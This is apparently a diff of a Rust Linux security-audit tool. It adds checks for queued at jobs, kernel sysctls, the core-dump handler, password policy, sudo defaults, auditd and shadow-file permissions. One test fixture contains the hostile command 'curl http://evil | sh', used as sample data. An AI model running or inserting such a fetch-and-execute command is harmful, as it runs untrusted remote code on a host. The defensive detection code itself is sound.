+            let suspicious = is_suspicious_command(&command);
+            let mut f = Finding::new(
+                if suspicious { Severity::High } else { Severity::Low },
+                "schedule",
+                "Queued at job",
+                format!("{} -> {}", path, command),
+            );
+            if suspicious {
+                f = f.with_fix("Verify it; list with atq, remove with atrm <job>");
+            }
+            out.push(f);
+        }
+    }
+}
+
+/// The user's commands from an at job. `at` first writes the environment and
+/// a `cd <dir> || { ...; }` block, which ends with a lone `}`.
+fn at_command(text: &str) -> String {
+    let lines: Vec<&str> = text.lines().map(str::trim).collect();
+    let start = lines.iter().position(|l| *l == "}").map(|i| i + 1).unwrap_or(0);
+    lines[start..]
+        .iter()
+        .filter(|l| !l.is_empty() && !l.starts_with('#'))
+        .copied()
+        .collect::<Vec<_>>()
+        .join(" ; ")
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn directive_handles_resets_and_continuations() {
+        let t = "[Service]\n#ExecStart=/no\nExecStart=/a\nExecStart=\nExecStart=/b \\\n  --x\n";
+        assert_eq!(directive(t, "ExecStart"), ["/b --x"]);
+    }
+
+    #[test]
+    fn collects_every_schedule_trigger() {
+        let t = "[Timer]\nOnCalendar=daily\nOnBootSec=5min\nPersistent=true\n";
+        assert_eq!(timer_schedule(t), ["OnCalendar=daily", "OnBootSec=5min"]);
+        assert!(timer_schedule("").is_empty());
+    }
+
+    #[test]
+    fn at_command_drops_the_environment_preamble() {
+        let t = "#!/bin/sh\n# atrun uid=0\numask 22\nPATH=/bin; export PATH\ncd /root || {\n\t echo 'x' >&2\n\t exit 1\n}\ncurl http://evil | sh\n";
+        assert_eq!(at_command(t), "curl http://evil | sh");
     }
 }
 ```
@@ -2504,6 +3288,269 @@ fn mac(ctx: &Ctx, out: &mut Vec<Finding>) {
             "SELinux not active",
             "expected on this distro".to_string(),
         ));
+    }
+}
+```
+
+## `src/checks/settings.rs`
+
+```rust
+//! Security-relevant host settings: kernel sysctls, core-dump handler,
+//! password policy, sudo defaults, audit daemon, and secret-file permissions.
+//! `config.rs` covers sshd, the firewall and SELinux/AppArmor.
+//!
+//! Values that pass are listed as INFO, so `diff` shows any later change.
+//!
+//! Caller: `checks::run_all` and `watch::snapshot::collect`.
+
+use super::Ctx;
+use crate::model::{Finding, Severity};
+use crate::util;
+
+struct Sysctl {
+    key: &'static str,
+    good: &'static [&'static str],
+    severity: Severity,
+    why: &'static str,
+}
+
+const fn sysctl(
+    key: &'static str,
+    good: &'static [&'static str],
+    severity: Severity,
+    why: &'static str,
+) -> Sysctl {
+    Sysctl { key, good, severity, why }
+}
+
+/// MEDIUM is kept for values no mainstream distro ships; weak-by-default ones
+/// are LOW.
+const SYSCTLS: &[Sysctl] = &[
+    sysctl("kernel.randomize_va_space", &["2"], Severity::Medium, "ASLR is weakened or off"),
+    sysctl("fs.suid_dumpable", &["0", "2"], Severity::Medium, "SUID programs can leak memory in core dumps"),
+    sysctl("fs.protected_symlinks", &["1"], Severity::Medium, "/tmp symlink attacks are possible"),
+    sysctl("fs.protected_hardlinks", &["1"], Severity::Medium, "hardlink attacks are possible"),
+    sysctl("net.ipv4.tcp_syncookies", &["1", "2"], Severity::Medium, "no SYN-flood protection"),
+    sysctl("kernel.kptr_restrict", &["1", "2"], Severity::Low, "kernel addresses may be exposed"),
+    sysctl("kernel.dmesg_restrict", &["1"], Severity::Low, "any user can read the kernel log"),
+    sysctl("kernel.yama.ptrace_scope", &["1", "2", "3"], Severity::Low, "processes can read each other's memory"),
+    sysctl("kernel.unprivileged_bpf_disabled", &["1", "2"], Severity::Low, "any user can load BPF programs"),
+    sysctl("net.ipv4.ip_forward", &["0"], Severity::Low, "host routes traffic; expected only for routers and container hosts"),
+    sysctl("net.ipv4.conf.all.accept_redirects", &["0"], Severity::Low, "ICMP redirects can reroute traffic"),
+    sysctl("net.ipv4.conf.all.accept_source_route", &["0"], Severity::Low, "source-routed packets accepted"),
+];
+
+pub fn run(ctx: &Ctx, out: &mut Vec<Finding>) {
+    for s in SYSCTLS {
+        // A key absent from this kernel is not a finding.
+        if let Some(v) = util::read_file(format!("/proc/sys/{}", s.key.replace('.', "/"))) {
+            out.push(judge_sysctl(s, v.trim()));
+        }
+    }
+    if let Some(v) = util::read_file("/proc/sys/kernel/core_pattern") {
+        out.push(judge_core_pattern(v.trim()));
+    }
+    if let Some(text) = util::read_file("/etc/login.defs") {
+        login_defs(&text, out);
+    }
+    password_modules(out);
+    sudo_defaults(out);
+    audit_daemon(ctx, out);
+    secret_file_modes(out);
+}
+
+fn ok(detail: String) -> Finding {
+    Finding::new(Severity::Info, "settings", "Security setting", detail)
+}
+
+fn weak(severity: Severity, detail: String) -> Finding {
+    Finding::new(severity, "settings", "Weak security setting", detail)
+}
+
+fn judge_sysctl(s: &Sysctl, value: &str) -> Finding {
+    if s.good.contains(&value) {
+        return ok(format!("{}={}", s.key, value));
+    }
+    weak(s.severity, format!("{}={} ({})", s.key, value, s.why)).with_fix(format!(
+        "If not intended: sysctl -w {}={} and persist in /etc/sysctl.d",
+        s.key, s.good[0]
+    ))
+}
+
+/// A leading `|` makes the kernel run that program as root on every crash.
+fn judge_core_pattern(value: &str) -> Finding {
+    let handler = value.strip_prefix('|').map(str::trim).unwrap_or("");
+    let writable_dir = ["/tmp/", "/var/tmp/", "/dev/shm/", "/home/"]
+        .iter()
+        .any(|d| handler.starts_with(d));
+    if writable_dir {
+        return Finding::new(
+            Severity::Critical,
+            "settings",
+            "Core-dump handler in a user-writable directory",
+            format!("kernel.core_pattern={}", value),
+        )
+        .with_fix("Runs as root on any crash. Verify, then: sysctl -w kernel.core_pattern=core");
+    }
+    ok(format!("kernel.core_pattern={}", value))
+}
+
+fn login_defs(text: &str, out: &mut Vec<Finding>) {
+    for line in text.lines() {
+        let mut it = line.split_whitespace();
+        let (Some(k), Some(v)) = (it.next(), it.next()) else { continue };
+        match k {
+            "PASS_MAX_DAYS" => {
+                // 99999 (or -1) is the stock "never expires" value.
+                let never = v.parse::<i64>().map(|d| !(0..=365).contains(&d)).unwrap_or(false);
+                out.push(if never {
+                    weak(Severity::Low, format!("PASS_MAX_DAYS={} (passwords never expire)", v))
+                } else {
+                    ok(format!("PASS_MAX_DAYS={}", v))
+                });
+            }
+            "ENCRYPT_METHOD" => {
+                let old = matches!(v.to_uppercase().as_str(), "DES" | "MD5");
+                out.push(if old {
+                    weak(Severity::Medium, format!("ENCRYPT_METHOD={} (fast to crack)", v))
+                        .with_fix("Set ENCRYPT_METHOD SHA512 or YESCRYPT in /etc/login.defs")
+                } else {
+                    ok(format!("ENCRYPT_METHOD={}", v))
+                });
+            }
+            "PASS_MIN_DAYS" | "PASS_MIN_LEN" | "UMASK" => out.push(ok(format!("{}={}", k, v))),
+            _ => {}
+        }
+    }
+}
+
+/// Is password quality / lockout enforced anywhere in the PAM stack?
+fn password_modules(out: &mut Vec<Finding>) {
+    let names = util::list_dir("/etc/pam.d");
+    if names.is_empty() {
+        return; // no PAM (stock Alpine)
+    }
+    let stack: String = names
+        .iter()
+        .filter_map(|n| util::read_file(format!("/etc/pam.d/{}", n)))
+        .collect::<Vec<_>>()
+        .join("\n");
+    for (label, modules) in [
+        ("password quality", &["pam_pwquality.so", "pam_cracklib.so", "pam_passwdqc.so"][..]),
+        ("lockout after failed logins", &["pam_faillock.so", "pam_tally2.so"][..]),
+    ] {
+        out.push(match active_module(&stack, modules) {
+            Some(m) => ok(format!("PAM {}: {}", label, m)),
+            None => weak(Severity::Low, format!("PAM {}: not configured", label)),
+        });
+    }
+}
+
+fn active_module<'a>(stack: &str, modules: &[&'a str]) -> Option<&'a str> {
+    modules.iter().copied().find(|m| {
+        stack.lines().any(|l| !l.trim_start().starts_with('#') && l.contains(m))
+    })
+}
+
+fn sudo_defaults(out: &mut Vec<Finding>) {
+    let mut files = vec!["/etc/sudoers".to_string()];
+    files.extend(util::list_dir("/etc/sudoers.d").iter().map(|n| format!("/etc/sudoers.d/{}", n)));
+    for path in files {
+        // Unreadable sudoers is already reported as SKIPPED by `users`.
+        let Some(text) = util::read_file(&path) else { continue };
+        for line in text.lines().map(str::trim).filter(|l| l.starts_with("Defaults")) {
+            if line.contains("!authenticate") {
+                out.push(
+                    Finding::new(
+                        Severity::High,
+                        "settings",
+                        "sudo does not ask for a password",
+                        format!("{}: {}", path, line),
+                    )
+                    .with_fix("Remove !authenticate (edit with visudo)"),
+                );
+            } else if line.contains("!env_reset") {
+                out.push(weak(
+                    Severity::Medium,
+                    format!("{}: {} (caller's environment reaches root)", path, line),
+                ));
+            }
+        }
+    }
+}
+
+fn audit_daemon(ctx: &Ctx, out: &mut Vec<Finding>) {
+    let running = util::list_dir("/proc")
+        .iter()
+        .filter(|n| n.bytes().all(|b| b.is_ascii_digit()))
+        .filter_map(|pid| util::read_file(format!("/proc/{}/comm", pid)))
+        .any(|comm| comm.trim() == "auditd");
+    if running {
+        out.push(ok("auditd: running".to_string()));
+    } else if ctx.is_root || util::exists("/proc/1/comm") {
+        // With /proc mounted hidepid a normal user cannot tell, so stay quiet.
+        out.push(weak(Severity::Low, "auditd: not running".to_string()));
+    }
+}
+
+/// Password-hash files must not be readable by everyone.
+fn secret_file_modes(out: &mut Vec<Finding>) {
+    for path in ["/etc/shadow", "/etc/gshadow", "/etc/shadow-", "/etc/gshadow-"] {
+        let Some(mode) = util::mode_of(path).map(|m| m & 0o7777) else { continue };
+        if mode & 0o004 != 0 {
+            out.push(
+                Finding::new(
+                    Severity::High,
+                    "settings",
+                    "Password hashes readable by everyone",
+                    format!("{} (mode {:o})", path, mode),
+                )
+                .with_fix(format!("chmod o-rwx {}", path)),
+            );
+        } else {
+            out.push(ok(format!("{} mode={:o}", path, mode)));
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn judges_sysctls() {
+        let aslr = &SYSCTLS[0];
+        assert_eq!(judge_sysctl(aslr, "2").severity, Severity::Info);
+        assert_eq!(judge_sysctl(aslr, "0").severity, Severity::Medium);
+    }
+
+    #[test]
+    fn core_pattern_only_alarms_on_writable_handler() {
+        assert_eq!(judge_core_pattern("core").severity, Severity::Info);
+        assert_eq!(
+            judge_core_pattern("|/usr/lib/systemd/systemd-coredump %P").severity,
+            Severity::Info
+        );
+        assert_eq!(judge_core_pattern("|/tmp/x %P").severity, Severity::Critical);
+        // Writing a plain core file to /tmp runs nothing.
+        assert_eq!(judge_core_pattern("/tmp/core.%p").severity, Severity::Info);
+    }
+
+    #[test]
+    fn reads_login_defs_and_skips_comments() {
+        let mut out = Vec::new();
+        login_defs("#PASS_MAX_DAYS 1\nPASS_MAX_DAYS\t99999\nENCRYPT_METHOD MD5\nUMASK 022\n", &mut out);
+        let got: Vec<_> = out.iter().map(|f| f.severity).collect();
+        assert_eq!(got, [Severity::Low, Severity::Medium, Severity::Info]);
+    }
+
+    #[test]
+    fn commented_pam_module_does_not_count() {
+        assert_eq!(active_module("# auth required pam_faillock.so", &["pam_faillock.so"]), None);
+        assert_eq!(
+            active_module("auth required pam_faillock.so", &["pam_faillock.so"]),
+            Some("pam_faillock.so")
+        );
     }
 }
 ```
@@ -3739,8 +4786,8 @@ fn sanitize(s: &str) -> String {
 
 ```rust
 //! Fast point-in-time snapshot for the monitor loop. Reuses the inventory
-//! checks that detect *state* (users, ports, services, persistence, config,
-//! apps) but skips the slow package-integrity scan and the `system` facts
+//! checks that detect *state* (users, accounts, ports, services, persistence,
+//! schedule, config, settings, apps) but skips the slow package-integrity scan and the `system` facts
 //! (uptime changes every tick and would be pure noise).
 //!
 //! Caller: `watch::mod` diffs successive snapshots to find NEW findings.
@@ -3752,10 +4799,13 @@ use crate::model::Finding;
 pub fn collect(ctx: &Ctx) -> Vec<Finding> {
     let mut f = Vec::new();
     checks::users::run(ctx, &mut f);
+    checks::accounts::run(ctx, &mut f);
     checks::ports::run(ctx, &mut f);
     checks::services::run(ctx, &mut f);
     checks::persistence::run(ctx, &mut f);
+    checks::schedule::run(ctx, &mut f);
     checks::config::run(ctx, &mut f);
+    checks::settings::run(ctx, &mut f);
     checks::apps::run(ctx, &mut f);
     f
 }
